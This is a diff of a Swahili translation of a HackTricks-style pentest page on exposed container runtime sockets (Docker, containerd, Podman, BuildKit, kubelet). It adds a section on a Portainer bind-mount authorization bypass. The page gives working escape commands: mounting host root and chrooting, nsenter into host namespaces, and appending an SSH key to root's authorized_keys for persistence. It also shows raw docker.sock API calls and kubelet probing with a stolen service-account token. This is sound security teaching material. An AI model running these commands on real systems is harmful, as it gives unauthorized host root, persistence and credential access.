@@ -1,22 +1,22 @@
-# API ya Runtime na Kufichuka kwa Daemon
+# <span class="translation-source-anchor" id="runtime-api-and-daemon-exposure"></span>Ufichuaji wa API ya Runtime na Daemon
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Muhtasari
+## <span class="translation-source-anchor" id="overview"></span>Muhtasari
 
-Matukio mengi halisi ya kuvamiwa kwa container hayaanzi kwa kutoroka namespace. Huanzia kwenye ufikiaji wa control plane ya runtime. Ikiwa workload inaweza kuwasiliana na `dockerd`, `containerd`, CRI-O, Podman, au kubelet kupitia Unix socket iliyowekwa ndani yake au TCP listener iliyo wazi, mshambuliaji anaweza kuomba container mpya yenye privileges zaidi, kuweka filesystem ya host, kujiunga na namespaces za host, au kupata taarifa nyeti za node. Katika hali hizo, runtime API ndiyo mpaka halisi wa usalama, na kuikompromiti ni karibu sawa na kuikompromiti host.
+Mashambulizi mengi halisi dhidi ya kontena hayaanzi kabisa kwa kukwepa namespace. Huanza kwa kupata ufikiaji wa mfumo mkuu wa udhibiti wa runtime. Ikiwa workload inaweza kuwasiliana na `dockerd`, `containerd`, CRI-O, Podman, au kubelet kupitia soketi ya Unix iliyowekwa ndani au kisikilizaji cha TCP kilichoachwa wazi, mshambuliaji anaweza kuomba kontena jipya lenye mapendeleo zaidi, kuweka mfumo wa faili wa hosti, kujiunga na namespaces za hosti, au kupata taarifa nyeti za nodi. Katika hali hizo, API ya runtime ndiyo mpaka halisi wa usalama, na kuidhuru ni karibu sawa na kuidhuru hosti.
 
-Ndiyo sababu kufichua runtime socket kunapaswa kurekodiwa kando na ulinzi wa kernel. Container yenye seccomp, capabilities, na MAC confinement za kawaida bado inaweza kuwa hatua moja tu ya API kutoka kwenye kuikompromiti host ikiwa `/var/run/docker.sock` au `/run/containerd/containerd.sock` imewekwa ndani yake. Kernel isolation ya container ya sasa inaweza kuwa inafanya kazi hasa kama ilivyokusudiwa huku management plane ya runtime ikiwa wazi kikamilifu.
+Hii ndiyo sababu kufichuliwa kwa soketi ya runtime kunapaswa kurekodiwa kando na ulinzi wa kernel. Kontena lenye seccomp ya kawaida, uwezo na udhibiti wa MAC bado linaweza kuwa hatua moja tu ya API kutoka kuathiriwa kwa hosti ikiwa `/var/run/docker.sock` au `/run/containerd/containerd.sock` imewekwa ndani yake. Kutenga kontena la sasa kwa kernel kunaweza kufanya kazi sawasawa kabisa na lilivyokusudiwa, huku mfumo wa usimamizi wa runtime ukiwa umeachwa wazi kikamilifu.
 
-## Miundo ya Ufikiaji wa Daemon
+## <span class="translation-source-anchor" id="daemon-access-models"></span>Miundo ya Ufikiaji wa Daemon
 
-Docker Engine kwa kawaida huweka API yake yenye privileges kupitia Unix socket ya ndani kwenye `unix:///var/run/docker.sock`. Kihistoria, pia imekuwa ikifikiwa kwa mbali kupitia TCP listeners kama `tcp://0.0.0.0:2375` au listener inayolindwa na TLS kwenye `2376`. Kufichua daemon kwa mbali bila TLS imara na uthibitishaji wa mteja kwa ufanisi hugeuza Docker API kuwa kiolesura cha root cha mbali.
+Docker Engine kwa kawaida hufichua API yake yenye mapendeleo kupitia soketi ya Unix ya ndani kwenye `unix:///var/run/docker.sock`. Kihistoria, pia imefichuliwa kwa mbali kupitia visikilizaji vya TCP kama `tcp://0.0.0.0:2375` au kisikilizaji kinacholindwa kwa TLS kwenye `2376`. Kuacha daemon wazi kwa ufikiaji wa mbali bila TLS thabiti na uthibitishaji wa mteja kwa hakika hugeuza API ya Docker kuwa kiolesura cha mbali cha root.
 
-containerd, CRI-O, Podman, na kubelet hutoa sehemu za ufikiaji zenye athari kubwa kama hizo. Majina na workflows hutofautiana, lakini mantiki haibadiliki. Ikiwa kiolesura kinamruhusu mpigaji kuunda workloads, kuweka host paths, kupata credentials, au kubadilisha containers zinazoendeshwa, kiolesura hicho ni njia ya usimamizi yenye privileges na kinapaswa kuchukuliwa hivyo.
+containerd, CRI-O, Podman, na kubelet hufichua maeneo mengine yenye athari kubwa yanayofanana. Majina na taratibu za kazi hutofautiana, lakini mantiki ni ileile. Ikiwa kiolesura kinamruhusu mpigaji kuunda workloads, kuweka njia za hosti, kupata vitambulisho, au kubadilisha kontena zinazoendeshwa, basi ni njia ya usimamizi yenye mapendeleo na kinapaswa kushughulikiwa ipasavyo.
 
-UI ya wavuti ya usimamizi wa container inaweza kufichua mpaka huo huo bila kumpa akaunti ya ndani ufikiaji wa moja kwa moja wa socket. Kwa mfano, [Portainer issue #493](https://github.com/portainer/portainer/issues/493) ilirekodi uwekaji upya wa nenosiri la msimamizi bila uthibitishaji katika build ya zamani ya 1.11.1. Ichukulie UI inayofikika ndani ya mfumo kama mwongozo wa kuchunguza tu: thibitisha build iliyosakinishwa na tabia ya uthibitishaji, udhibiti halisi wa msimamizi, na kama endpoint yake inayosimamiwa inaweza kuunda containers zenye host bind mount inayoweza kuandikwa. [Portainer documents](https://docs.portainer.io/admin/environments/add/docker/socket) zinaeleza kuwa usimamizi unaotegemea socket unahitaji ufikiaji wa Docker socket; endpoint ya rootless au yenye vikwazo hubadilisha athari kwa host. Usihitimishe kuwa kuna dosari ya uthibitishaji au ufikiaji wa root wa host kutokana na jina la process, port, au toleo pekee.
+Kiolesura cha wavuti cha usimamizi wa kontena kinaweza kufichua mpaka huohuo bila kutoa ufikiaji wa moja kwa moja wa akaunti ya ndani kwenye soketi. Kwa mfano, [toleo la Portainer #493](https://github.com/portainer/portainer/issues/493) lilirekodi uwezekano wa kuweka upya nenosiri la msimamizi bila uthibitishaji katika toleo la zamani la 1.11.1. Chukulia UI inayoweza kufikiwa ndani ya mfumo kama kidokezo cha kuchunguza tu: thibitisha toleo lililosakinishwa na tabia ya uthibitishaji, udhibiti halisi wa msimamizi, na iwapo endpoint inayosimamiwa nayo inaweza kuunda kontena lenye mount ya hosti inayoweza kuandikwa. [Nyaraka za Portainer](https://docs.portainer.io/admin/environments/add/docker/socket) zinaeleza kuwa usimamizi unaotegemea soketi unahitaji ufikiaji wa soketi ya Docker; endpoint isiyo ya root au iliyowekewa vizuizi hubadilisha athari kwa hosti. Usihitimishe kuwa kuna hitilafu ya uthibitishaji au ufikiaji wa root wa hosti kwa kutegemea jina la mchakato, port, au mfuatano wa toleo pekee.
 
-Njia za kawaida za ndani zinazostahili kuchunguzwa ni:
+Njia za kawaida za ndani zinazofaa kukaguliwa ni:
 
 ```text
 /var/run/docker.sock
@@ -29,24 +29,38 @@ Njia za kawaida za ndani zinazostahili kuchunguzwa ni:
 /run/firecracker-containerd.sock
 ```
 
-Mifumo ya zamani au maalum zaidi inaweza pia kufichua endpoints kama `dockershim.sock`, `frakti.sock`, au `rktlet.sock`. Hizi si za kawaida sana katika mazingira ya kisasa, lakini zikikutana nazo zinapaswa kushughulikiwa kwa tahadhari hiyo hiyo kwa sababu zinawakilisha sehemu za udhibiti wa runtime badala ya sockets za kawaida za programu.
+Mifumo ya zamani au maalumu zaidi inaweza pia kufichua endpoint kama `dockershim.sock`, `frakti.sock`, au `rktlet.sock`. Hizi si za kawaida sana katika mazingira ya kisasa, lakini zikikutana nazo zinapaswa kuchukuliwa kwa tahadhari hiyo hiyo kwa sababu zinawakilisha sehemu za udhibiti wa runtime, si soketi za kawaida za programu.
 
-## Ufikiaji Salama wa Mbali
+### <span class="translation-source-anchor" id="validate-equivalent-docker-api-mount-forms-at-the-management-proxy"></span>Thibitisha miundo sawia ya mount ya Docker API kwenye proksi ya usimamizi
 
-Ikiwa daemon lazima ifikiwe nje ya socket ya ndani, muunganisho unapaswa kulindwa kwa TLS na ikiwezekana kutumia uthibitishaji wa pande zote, ili daemon ithibitishe mteja na mteja athibitishe daemon. Tabia ya zamani ya kufungua daemon ya Docker kupitia HTTP isiyosimbwa kwa urahisi ni mojawapo ya makosa hatari zaidi katika usimamizi wa container kwa sababu API ina uwezo wa kutosha kuunda containers zenye upendeleo moja kwa moja.
+Kiolesura cha usimamizi kinaweza kuruhusu uundaji wa kontena huku kikikataza uunganishaji wa saraka za mwenyeji. Mifuatano ya `HostConfig.Binds` na vitu vya `HostConfig.Mounts` vinaweza kuomba uunganishaji wa saraka kupitia Docker API. Wakala wa Portainer wa kuunda kontena ulikagua `Binds` lakini ukakosa maingizo ya `Mounts` yenye `Type: "bind"`. Mtumiaji aliyeingia bila haki za msimamizi, lakini mwenye ruhusa ya kuunda kontena, angeweza kutumia sehemu mbadala licha ya kizuizi cha uunganishaji wa saraka.<sup>[[3]](#references)[[4]](#references)</sup> Kipande husika cha mwili wa ombi ni:<sup>[[3]](#references)</sup>
 
-Muundo wa kihistoria wa usanidi wa Docker ulikuwa hivi:
+```json
+{
+  "HostConfig": {
+    "Mounts": [{"Type": "bind", "Source": "/host/path", "Target": "/mnt/host"}]
+  }
+}
+```
+
+Ikiwa wakala aliyeathiriwa anakubali ombi, daemon huunganisha chanzo kwa kutumia ruhusa zake; uunganishaji wa kusoma na kuandika unaweza kufichua faili za mwenyeji kwa kontena. Hili ni pengo katika uidhinishaji wa wakala, si ufikiaji usiohitaji uthibitishaji wa daemon ya Docker. Jaribu miundo yote miwili ya API unapokagua kizuizi cha wakala cha uunganishaji wa saraka.<sup>[[3]](#references)</sup>
+
+## <span class="translation-source-anchor" id="secure-remote-access"></span>Ufikiaji wa Mbali Salama
+
+Ikiwa daemon lazima ifikiwe kutoka nje ya soketi ya ndani, muunganisho unapaswa kulindwa kwa TLS na ikiwezekana uthibitishaji wa pande zote, ili daemon ithibitishe mteja na mteja aithibitishe daemon. Desturi ya zamani ya kufungua daemon ya Docker kupitia HTTP isiyosimbwa kwa urahisi ni mojawapo ya makosa hatari zaidi katika usimamizi wa kontena, kwa sababu API ina uwezo wa kutosha kuunda kontena zenye marupurupu moja kwa moja.
+
+Muundo wa kihistoria wa usanidi wa Docker ulionekana hivi:
 
 ```bash
 DOCKER_OPTS="-H unix:///var/run/docker.sock -H tcp://192.168.56.101:2376"
 sudo service docker restart
 ```
 
-Kwenye hosts zinazotumia systemd, mawasiliano ya daemon yanaweza pia kuonekana kama `fd://`, ikimaanisha kuwa mchakato hurithi socket iliyofunguliwa mapema kutoka kwa systemd badala ya kuifunga moja kwa moja. Jambo muhimu si sintaksia yenyewe, bali athari zake kwa usalama. Daemon inaposikiliza nje ya socket ya ndani yenye ruhusa zilizodhibitiwa kwa ukali, usalama wa usafirishaji na uthibitishaji wa client huwa lazima badala ya kuwa hatua za hiari za kuimarisha usalama.
+Kwenye mifumo ya seva pangishi inayotegemea systemd, mawasiliano ya daemon yanaweza pia kuonekana kama `fd://`, ikimaanisha kuwa mchakato hurithi soketi iliyofunguliwa awali na systemd badala ya kuifunga moja kwa moja. Somo muhimu si sintaksia halisi, bali ni matokeo ya kiusalama. Pindi daemon inaposikiliza nje ya soketi ya ndani yenye ruhusa zilizodhibitiwa kwa ukali, usalama wa usafirishaji na uthibitishaji wa mteja huwa lazima badala ya kuwa uimarishaji wa hiari.
 
-## Matumizi mabaya
+## <span class="translation-source-anchor" id="abuse"></span>Matumizi Mabaya
 
-Ikiwa runtime socket ipo, thibitisha ni ipi, kama client inayooana inapatikana, na kama ufikiaji wa HTTP au gRPC ghafi unawezekana:
+Ikiwa soketi ya runtime ipo, thibitisha ni ipi, kama kuna mteja anayeendana nayo, na kama ufikiaji wa HTTP ghafi au gRPC unawezekana:
 
 ```bash
 find / -maxdepth 3 \( -name docker.sock -o -name containerd.sock -o -name crio.sock -o -name podman.sock -o -name kubelet.sock \) 2>/dev/null
@@ -60,11 +74,11 @@ crictl --runtime-endpoint unix:///var/run/crio/crio.sock ps 2>/dev/null
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers 2>/dev/null
 ```
 
-Amri hizi ni muhimu kwa sababu hutofautisha kati ya njia isiyofanya kazi, socket iliyomountiwa lakini isiyoweza kufikiwa, na API hai yenye ruhusa za juu. Ikiwa client itafaulu, swali linalofuata ni kama API inaweza kuzindua container mpya yenye bind mount ya host au kushiriki namespace ya host.
+Amri hizi ni muhimu kwa sababu zinatofautisha njia isiyofanya kazi, soketi iliyowekwa lakini isiyofikika, na API hai yenye marupurupu. Ikiwa mteja anafanikiwa, swali linalofuata ni kama API inaweza kuzindua kontena jipya lenye uunganishaji wa saraka ya mwenyeji au kushiriki nafasi za majina za mwenyeji.
 
-### Wakati Hakuna Client Iliyosakinishwa
+### <span class="translation-source-anchor" id="when-no-client-is-installed"></span>Wakati Hakuna Mteja Aliyesakinishwa
 
-Kutokuwepo kwa `docker`, `podman`, au CLI nyingine rahisi kutumia hakumaanishi kwamba socket iko salama. Docker Engine hutumia HTTP kupitia Unix socket yake, na Podman hutoa API inayooana na Docker pamoja na API ya asili ya Libpod kupitia `podman system service`. Hiyo inamaanisha mazingira madogo yenye `curl` pekee yanaweza kutosha kuendesha daemon:
+Kutokuwepo kwa `docker`, `podman`, au CLI nyingine rafiki kwa mtumiaji hakumaanishi kuwa soketi ni salama. Docker Engine hutumia HTTP kupitia soketi yake ya Unix, na Podman hutoa API inayooana na Docker na API asilia ya Libpod kupitia `podman system service`. Hii inamaanisha kuwa mazingira madogo yenye `curl` pekee bado yanaweza kutosha kuendesha daemon:
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -78,37 +92,37 @@ curl --unix-socket /run/podman/podman.sock http://d/_ping
 curl --unix-socket /run/podman/podman.sock http://d/v1.40.0/images/json
 ```
 
-Kwa utekelezaji wa msimbo wa PHP uliozuiwa na `open_basedir`, [miunganisho ya Unix socket bado ni njia tofauti](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) ikiwa mchakato wa PHP una ruhusa ya OS ya kuunganisha.
+Kwa utekelezaji wa msimbo wa PHP uliozuiwa na `open_basedir`, [miunganisho ya soketi za Unix bado ni njia tofauti](../../../network-services-pentesting/pentesting-web/php-tricks-esp/php-useful-functions-disable_functions-open_basedir-bypass/#unix-sockets-outside-open_basedir) ikiwa mchakato wa PHP una ruhusa ya mfumo wa uendeshaji ya kuunganisha.
 
-Hili ni muhimu wakati wa post-exploitation kwa sababu wakati mwingine watetezi huondoa client binaries za kawaida lakini huacha management socket ikiwa imewekwa. Kwenye hosts za Podman, kumbuka kuwa path yenye thamani kubwa hutofautiana kati ya deployments za rootful na rootless: `unix:///run/podman/podman.sock` kwa service instances za rootful na `unix://$XDG_RUNTIME_DIR/podman/podman.sock` kwa rootless.
+Hili ni muhimu wakati wa uchunguzi baada ya uvamizi, kwa sababu wakati mwingine watetezi huondoa programu za kawaida za mteja lakini huacha soketi ya usimamizi ikiwa imewekwa. Kwenye seva pangishi za Podman, kumbuka kuwa njia yenye thamani kubwa hutofautiana kati ya usanidi wenye root na usio na root: `unix:///run/podman/podman.sock` kwa huduma zenye root na `unix://$XDG_RUNTIME_DIR/podman/podman.sock` kwa zile zisizo na root.
 
-### Mfano Kamili: Docker Socket Hadi Root ya Host
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-root"></span>Mfano Kamili: Kutoka kwenye Soketi ya Docker hadi Root ya Host
 
-Ikiwa `docker.sock` inaweza kufikiwa, escape ya kawaida ni kuanzisha container mpya inayoweka host root filesystem kisha kutumia `chroot` kuingia ndani yake:
+Ikiwa `docker.sock` inafikika, njia ya kawaida ya kutoroka ni kuanzisha kontena jipya linaloweka mfumo wa faili wa root wa hosti, kisha kufanya `chroot` ndani yake:
 
 ```bash
 docker -H unix:///var/run/docker.sock images
 docker -H unix:///var/run/docker.sock run --rm -it -v /:/host ubuntu:24.04 chroot /host /bin/bash
 ```
 
-Hii hutoa uwezo wa kutekeleza amri moja kwa moja kama root wa host kupitia Docker daemon. Athari hazikomei kwenye kusoma faili. Akiwa ndani ya container mpya, mshambuliaji anaweza kubadilisha faili za host, kukusanya credentials, kupandikiza persistence, au kuanzisha workloads nyingine zenye privileges.
+Hii hutoa utekelezaji wa moja kwa moja kama root wa hosti kupitia daemon ya Docker. Athari zake haziishii kwenye kusoma faili. Akiwa ndani ya kontena jipya, mshambuliaji anaweza kubadilisha faili za hosti, kuvuna vitambulisho vya kuingia, kupandikiza njia za kudumu za kufikia mfumo, au kuanzisha mizigo mingine ya kazi yenye haki za juu.
 
-### Mfano Kamili: Docker Socket Hadi Host Namespaces
+### <span class="translation-source-anchor" id="full-example-docker-socket-to-host-namespaces"></span>Mfano Kamili: Kutoka kwenye Soketi ya Docker hadi Nafasi za Majina za Hosti
 
-Ikiwa mshambuliaji anapendelea kuingia kwenye namespaces badala ya kupata ufikiaji wa mfumo wa faili pekee:
+Ikiwa mshambuliaji anapendelea kuingia kwenye nafasi za majina badala ya kufikia mfumo wa faili pekee:
 
 ```bash
 docker -H unix:///var/run/docker.sock run --rm -it --pid=host --privileged ubuntu:24.04 bash
 nsenter --target 1 --mount --uts --ipc --net --pid -- bash
 ```
 
-Njia hii hufikia host kwa kuomba runtime iunde container mpya yenye ufikiaji wa namespace za host uliobainishwa wazi, badala ya kutumia vibaya container ya sasa.
+Njia hii hufikia hosti kwa kuiomba runtime iunde kontena jipya lenye ufichuaji bayana wa nafasi za majina za hosti, badala ya kutumia vibaya kontena lililopo.
 
-### Mfumo wa Persistence kupitia Docker Socket
+### <span class="translation-source-anchor" id="docker-socket-persistence-pattern"></span>Muundo wa Kudumu wa Soketi ya Docker
 
-Udhibiti wa runtime unaweza pia kutumiwa kudumisha ufikiaji badala ya kutumia shell mara moja tu. Mfumo wa jumla ni kuunda helper container yenye host mount, kuandika nyenzo za ufikiaji zilizoidhinishwa au startup hook kwenye filesystem ya host iliyomountiwa, kisha kuthibitisha kuwa host inaitumia.
+Udhibiti wa runtime unaweza pia kutumiwa kudumisha ufikiaji badala ya kutumia ganda mara moja tu. Muundo wa jumla ni kuunda kontena saidizi lenye mount ya hosti, kuandika nyenzo za ufikiaji zilizoidhinishwa au ndoano ya uanzishaji kwenye mfumo wa faili wa hosti uliowekwa, kisha kuthibitisha kuwa hosti inaitumia.
 
-Mfano wa muundo:
+Muundo wa mfano:
 
 ```bash
 docker -H unix:///var/run/docker.sock run -d --name helper -v /:/host ubuntu:24.04 sleep infinity
@@ -117,11 +131,11 @@ docker -H unix:///var/run/docker.sock cp ./id_ed25519.pub helper:/tmp/key.pub
 docker -H unix:///var/run/docker.sock exec helper sh -c 'cat /tmp/key.pub >>/host/root/.ssh/authorized_keys'
 ```
 
-Wazo hilo hilo linaweza kulenga systemd units, vipande vya cron, faili za kuanzisha programu, au funguo za SSH, kutegemea operator anachotaka kuthibitisha. Jambo muhimu ni kwamba mabadiliko endelevu hufanywa kupitia mamlaka ya daemon ya runtime juu ya filesystem ya host, si kupitia ruhusa za ziada ndani ya container ya awali.
+Wazo hilo hilo linaweza kulenga vitengo vya systemd, vipande vya cron, faili za uanzishaji wa programu, au funguo za SSH, kulingana na kile ambacho mhusika anataka kuthibitisha. Jambo muhimu ni kwamba mabadiliko yanayodumisha ufikiaji hufanywa kupitia mamlaka ya daemon ya runtime juu ya mfumo wa faili wa hosti, si kupitia haki za ziada ndani ya kontena asilia.
 
-### Raw Docker API Helper Pivot
+### <span class="translation-source-anchor" id="raw-docker-api-helper-pivot"></span>Uhamisho kupitia Msaidizi wa API Ghafi ya Docker
 
-Docker CLI inapokosekana, mtiririko huo huo wa kutumia helper yenye host mount unaweza kuendeshwa kupitia HTTP kwa kutumia Unix socket. Mtiririko wa jumla ni: thibitisha API, unda container ya helper yenye host bind mount, iwashe, unda exec instance, kisha uanzishe exec hiyo.
+CLI ya Docker inapokosekana, mtiririko huohuo wa msaidizi wenye mount ya hosti unaweza kuendeshwa kupitia HTTP kwenye soketi ya Unix. Mtiririko wa jumla ni: thibitisha API, unda kontena saidizi lenye bind mount ya hosti, lianzishe, unda mfano wa exec, kisha uanzishe exec hiyo.
 
 ```bash
 curl --unix-socket /var/run/docker.sock http://localhost/_ping
@@ -136,11 +150,11 @@ curl --unix-socket /var/run/docker.sock \
   -X POST http://localhost/v1.54/containers/helper/exec
 ```
 
-Ombi la mwisho la `/exec/<id>/start` hutegemea exec ID iliyorejeshwa, lakini hoja ya usalama haitegemei jinsi JSON inavyoshughulikiwa: ufikiaji wa moja kwa moja wa API ya daemon ya Docker inayoendeshwa kama root unatosha kuomba workload saidizi yenye nguvu zaidi.
+Ombi la mwisho la `/exec/<id>/start` hutegemea kitambulisho cha exec kilichorejeshwa, lakini hoja ya usalama haitegemei muundo halisi wa JSON: ufikiaji ghafi wa API kwa daemon ya Docker inayoendeshwa kama root unatosha kuomba mzigo saidizi wenye uwezo mkubwa zaidi.
 
-### Mfano Kamili: Socket ya containerd
+### <span class="translation-source-anchor" id="full-example-containerd-socket"></span>Mfano Kamili: Soketi ya containerd
 
-Socket ya `containerd` iliyowekwa kwa kawaida huwa hatari vivyo hivyo:<sup>[[1]](#references)</sup>
+Soketi ya `containerd` iliyowekwa kwa kawaida huwa hatari vilevile:<sup>[[1]](#references)</sup>
 
 ```bash
 ctr --address /run/containerd/containerd.sock images pull docker.io/library/busybox:latest
@@ -148,7 +162,7 @@ ctr --address /run/containerd/containerd.sock run --tty --privileged --mount typ
 chroot /host /bin/sh
 ```
 
-Ikiwa kuna client inayofanana zaidi na Docker, `nerdctl` inaweza kuwa rahisi zaidi kutumia kuliko `ctr` kwa sababu ina flags zinazojulikana kama `--privileged`, `--pid=host`, na `-v`:
+Ikiwa kuna kiteja kinachofanana zaidi na Docker, `nerdctl` kinaweza kuwa rahisi zaidi kuliko `ctr` kwa sababu kinafichua alama za chaguo zinazojulikana kama `--privileged`, `--pid=host`, na `-v`:
 
 ```bash
 nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -it \
@@ -156,20 +170,20 @@ nerdctl --address /run/containerd/containerd.sock --namespace k8s.io run --rm -i
 chroot /host /bin/sh
 ```
 
-Athari bado ni kudhibiti host. Hata kama zana mahususi za Docker hazipo, runtime API nyingine bado inaweza kutoa uwezo uleule wa usimamizi. Kwenye nodi za Kubernetes, `crictl` pia inaweza kutosha kwa reconnaissance na mwingiliano na kontena kwa sababu huwasiliana moja kwa moja na endpoint ya CRI.
+Athari yake tena ni kuathiriwa kwa hosti. Hata kama zana mahususi za Docker hazipo, API nyingine ya runtime bado inaweza kutoa mamlaka sawa ya kiutawala. Kwenye nodi za Kubernetes, `crictl` pia inaweza kutosha kwa uchunguzi wa awali na mawasiliano na kontena kwa sababu huzungumza moja kwa moja na endpoint ya CRI.
 
-### BuildKit Socket
+### <span class="translation-source-anchor" id="buildkit-socket"></span>Soketi ya BuildKit
 
-Ni rahisi kupuuzia `buildkitd` kwa sababu mara nyingi watu hudhani ni "backend ya build tu", lakini daemon bado ni control plane yenye mamlaka makubwa. `buildkitd.sock` inayoweza kufikiwa inaweza kumruhusu mshambulizi kutekeleza hatua zozote za build, kukagua uwezo wa worker, kutumia contexts za ndani kutoka kwenye mazingira yaliyoathiriwa, na kuomba entitlements hatari kama `network.host` au `security.insecure` ikiwa daemon imesanidiwa kuziruhusu.
+`buildkitd` ni rahisi kupuuzwa kwa sababu mara nyingi watu hudhani ni "sehemu tu ya nyuma ya ujenzi", lakini daemon bado ni safu ya udhibiti yenye haki za juu. Soketi ya `buildkitd.sock` inayofikika inaweza kumwezesha mshambuliaji kuendesha hatua za ujenzi kiholela, kukagua uwezo wa worker, kutumia miktadha ya ndani kutoka kwenye mazingira yaliyoathiriwa, na kuomba ruhusa hatari kama vile `network.host` au `security.insecure` ikiwa daemon imesanidiwa kuziruhusu.
 
-Muingiliano wa awali unaofaa ni:
+Muingiliano wa kwanza unaofaa ni:
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock debug workers
 buildctl --addr unix:///run/buildkit/buildkitd.sock du
 ```
 
-Ikiwa daemon inakubali maombi ya build, jaribu kuona kama entitlements zisizo salama zinapatikana:
+Ikiwa daemon inakubali maombi ya ujenzi, jaribu kuona kama ruhusa zisizo salama zinapatikana:
 
 ```bash
 buildctl --addr unix:///run/buildkit/buildkitd.sock build \
@@ -181,13 +195,13 @@ buildctl --addr unix:///run/buildkit/buildkitd.sock build \
   --output type=local,dest=/tmp/buildkit-out
 ```
 
-Athari halisi hutegemea usanidi wa daemon, lakini huduma ya BuildKit ya rootful yenye entitlements zisizo na vizuizi si urahisishaji usio na madhara kwa wasanidi. Ichukulie kama sehemu nyingine ya kiutawala yenye thamani kubwa, hasa kwenye CI runners na nodi za build zinazotumiwa kwa pamoja.
+Athari halisi hutegemea usanidi wa daemon, lakini huduma ya BuildKit inayoendeshwa kama root yenye ruhusa zilizolegezwa si urahisishaji usio na madhara kwa wasanidi programu. Ichukulie kama sehemu nyingine ya kiutawala yenye thamani kubwa, hasa kwenye viendeshi vya CI na nodi za ujenzi zinazotumiwa kwa pamoja.
 
-### Kubelet API Kupitia TCP
+### <span class="translation-source-anchor" id="kubelet-api-over-tcp"></span>Kubelet API kupitia TCP
 
-Kubelet si container runtime, lakini bado ni sehemu ya usimamizi wa node na mara nyingi hujadiliwa ndani ya mpaka huohuo wa uaminifu. Ikiwa port salama ya kubelet `10250` inaweza kufikiwa kutoka kwenye workload, au ikiwa credentials za node, kubeconfigs au haki za proxy zimefichuliwa, mshambulizi anaweza kuorodhesha Pods, kupata logs au kutekeleza amri kwenye containers za node bila kupitia njia ya admission ya Kubernetes API server.
+Kubelet si runtime ya kontena, lakini bado ni sehemu ya ndege ya usimamizi wa nodi na mara nyingi hujumuishwa katika mjadala uleule wa mipaka ya uaminifu. Ikiwa lango salama la kubelet `10250` linafikiwa kutoka kwenye mzigo wa kazi, au ikiwa vitambulisho vya nodi, kubeconfig, au haki za proksi zimefichuliwa, mshambulizi anaweza kuorodhesha Pods, kupata kumbukumbu, au kutekeleza amri katika kontena za ndani ya nodi bila kugusa kamwe njia ya udhibiti wa uandikishaji ya seva ya API ya Kubernetes.
 
-Anza kwa ugunduzi rahisi:
+Anza kwa ugunduzi wa haraka:
 
 ```bash
 curl -sk https://127.0.0.1:10250/pods
@@ -196,11 +210,11 @@ TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null)
 curl -sk -H "Authorization: Bearer $TOKEN" https://127.0.0.1:10250/pods
 ```
 
-Ikiwa njia ya kubelet au API-server proxy inaidhinisha `exec`, client inayotumia WebSocket inaweza kuitumia kutekeleza code kwenye containers nyingine kwenye node. Hii pia ndiyo sababu ruhusa ya `get` pekee kwenye `nodes/proxy` ni hatari zaidi kuliko inavyoweza kuonekana: request bado inaweza kufikia endpoints za kubelet zinazotekeleza commands, na mwingiliano huo wa moja kwa moja na kubelet hauonekani kwenye logs za kawaida za Kubernetes audit.<sup>[[2]](#references)</sup>
+Ikiwa njia ya proksi ya kubelet au seva ya API inaidhinisha `exec`, mteja anayeweza kutumia WebSocket anaweza kuitumia kutekeleza msimbo katika kontena nyingine kwenye nodi. Hii pia ndiyo sababu `nodes/proxy` yenye ruhusa ya `get` pekee ni hatari zaidi kuliko inavyoweza kuonekana: ombi bado linaweza kufikia vituo vya kubelet vinavyotekeleza amri, na mwingiliano huo wa moja kwa moja na kubelet hauonekani katika kumbukumbu za kawaida za ukaguzi za Kubernetes.<sup>[[2]](#references)</sup>
 
-## Ukaguzi
+## <span class="translation-source-anchor" id="checks"></span>Ukaguzi
 
-Lengo la ukaguzi huu ni kubaini kama container inaweza kufikia management plane yoyote ambayo ilipaswa kubaki nje ya mpaka wa uaminifu.
+Lengo la ukaguzi huu ni kubaini ikiwa kontena linaweza kufikia ndege yoyote ya usimamizi ambayo ilipaswa kubaki nje ya mpaka wa uaminifu.
 
 ```bash
 mount | grep -E '/var/run|/run|docker.sock|containerd.sock|crio.sock|podman.sock|kubelet.sock'
@@ -209,26 +223,27 @@ env | grep -E 'DOCKER_HOST|CONTAINERD_ADDRESS|CRI_CONFIG_FILE|BUILDKIT_HOST|XDG_
 find /run /var/run -maxdepth 3 \( -name 'buildkitd.sock' -o -name 'podman.sock' \) 2>/dev/null
 ```
 
-Kinachovutia hapa:
+Mambo ya kuzingatia hapa:
 
-- Socket ya runtime iliyowekwa kama mount kwa kawaida ni njia ya moja kwa moja ya kupata mamlaka ya usimamizi, badala ya kufichua taarifa tu.
-- Listener ya TCP kwenye `2375` bila TLS inapaswa kuchukuliwa kuwa hali inayowezesha mfumo kuathiriwa kwa mbali.
-- Vigezo vya mazingira kama `DOCKER_HOST` mara nyingi hufichua kuwa workload iliundwa kimakusudi ili kuwasiliana na runtime ya host.
+- Soketi ya runtime iliyopachikwa kwa kawaida ni njia ya moja kwa moja ya kupata mamlaka ya kiutawala, si ufichuaji wa taarifa tu.
+- Kisiki cha TCP kwenye `2375` bila TLS kinapaswa kuchukuliwa kuwa hali ya mfumo kuathiriwa kwa mbali.
+- Vigezo vya mazingira kama vile `DOCKER_HOST` mara nyingi hufichua kuwa mzigo wa kazi uliundwa kimakusudi kuwasiliana na runtime ya mwenyeji.
 
-## Chaguo-msingi za Runtime
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Mipangilio Chaguomsingi ya Mazingira ya Uendeshaji
 
-| Runtime / jukwaa | Hali ya chaguo-msingi | Tabia ya chaguo-msingi | Kudhoofisha kwa mikono kunakotokea mara nyingi |
+| Mazingira ya uendeshaji / mfumo | Hali chaguomsingi | Tabia chaguomsingi | Njia za kawaida za kudhoofisha mwenyewe |
 | --- | --- | --- | --- |
-| Docker Engine | Socket ya Unix ya ndani kwa chaguo-msingi | `dockerd` husikiliza kwenye socket ya ndani na daemon kwa kawaida hutumia root | kuweka `/var/run/docker.sock` kama mount, kufichua `tcp://...:2375`, TLS dhaifu au kutokuwepo kabisa kwenye `2376` |
